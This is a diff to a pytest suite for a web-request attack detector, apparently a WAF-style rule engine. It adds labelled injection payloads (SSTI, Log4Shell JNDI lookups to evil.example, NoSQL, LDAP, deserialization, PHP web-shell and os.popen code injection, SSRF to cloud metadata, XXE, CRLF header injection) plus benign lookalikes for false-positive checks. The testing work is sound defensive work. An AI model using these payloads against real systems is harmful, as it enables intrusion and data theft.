@@ -3,7 +3,8 @@
 import pytest
 
 from brain.eyes import normalise
-from brain.rules import match_rules
+from brain.rules import match_request, match_rules
+from scripts.eval_corpus import BENIGN_ODD
 
 
 @pytest.mark.parametrize(
@@ -37,6 +38,26 @@ from brain.rules import match_rules
         ("page=php://filter/convert.base64-encode/resource=index.php", "path-traversal-absolute"),
         ("path=C:\\windows\\system32\\drivers\\etc\\hosts", "path-traversal-absolute"),
         ("f=%2Fvar%2Flog%2Fauth.log", "path-traversal-absolute"),
+        # more families
+        ("q={{7*7}}", "ssti"),
+        ("q={{config.__class__.__init__.__globals__}}", "ssti"),
+        ("q=${7*7}", "ssti"),
+        ("q=<%= 7*7 %>", "ssti"),
+        ("q=${jndi:ldap://evil.example/a}", "log4shell"),
+        ("q=${${lower:j}ndi:ldap://evil.example/a}", "log4shell"),
+        ('email={"$ne": null}', "nosql-operator"),
+        ("user[$ne]=x&pass[$gt]=", "nosql-operator"),
+        ("q=*)(uid=*))(|(uid=*", "ldap-injection"),
+        ("q=admin)(&)", "ldap-injection"),
+        ('q=O:8:"stdClass":0:{}', "deserialization"),
+        ("q=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==", "deserialization"),
+        ("q=__import__('os').popen('id').read()", "code-injection"),
+        ("q=eval(base64_decode('cGhwaW5mbygpOw=='))", "code-injection"),
+        ("q=<?php system($_GET['c']); ?>", "code-injection"),
+        ("url=http://169.254.169.254/latest/meta-data/", "ssrf"),
+        ("url=http://localhost:8080/admin", "ssrf"),
+        ("url=dict://localhost:11211/info", "ssrf"),
+        ('body=<!DOCTYPE foo [<!ENTITY xxe SYSTEM "x">]><foo>&xxe;</foo>', "xxe"),
     ],
 )
 def test_attacks_are_matched(payload, rule_id):
@@ -60,6 +81,15 @@ def test_attacks_are_matched(payload, rule_id):
         "q=profile and file transfer",
         "redirect=https://example.com/home",
         "q=log in",
+        "q=the system (and its parts) works well",
+        "q=use {{name}} as a placeholder",
+        "q=cost is $5 and $10",
+        "q=Location: Berlin",
+        "q=evaluate the options",
+        "q=ldap is a protocol",
+        "q=127 apples and 10 pears",
+        "q=eval is short for evaluation",
+        "q=a (b) (c)",
     ],
 )
 def test_normal_traffic_is_not_matched(benign):
@@ -68,3 +98,20 @@ def test_normal_traffic_is_not_matched(benign):
 
 def test_rules_use_the_eyes_normaliser():
     assert normalise("A%2f**%2fB%2520C") == "a b c"
+
+
+def test_no_harmless_odd_input_trips_a_rule():
+    for text in BENIGN_ODD:
+        # A line break in a URL query is header injection by design, so multi-line text is body-only.
+        query = "" if "\n" in text else f"q={text}"
+        assert match_request("/rest/products/search", query, [text]) is None, text
+
+
+@pytest.mark.parametrize("query", ["q=x%0d%0aSet-Cookie:%20a=b", "q=x\r\nX-Injected: 1", "q=a%0aLocation:%20/evil", "q=%250d%250a"])
+def test_line_breaks_in_the_query_or_path_are_header_injection(query):
+    assert match_request("/p", query, []).id == "crlf-injection"
+    assert match_request("/p%0d%0aX:1", "", []).id == "crlf-injection"
+
+
+def test_line_breaks_in_a_body_are_just_text():
+    assert match_request("/api/Feedbacks", "", ["first line\nsecond line\r\nthird"]) is None
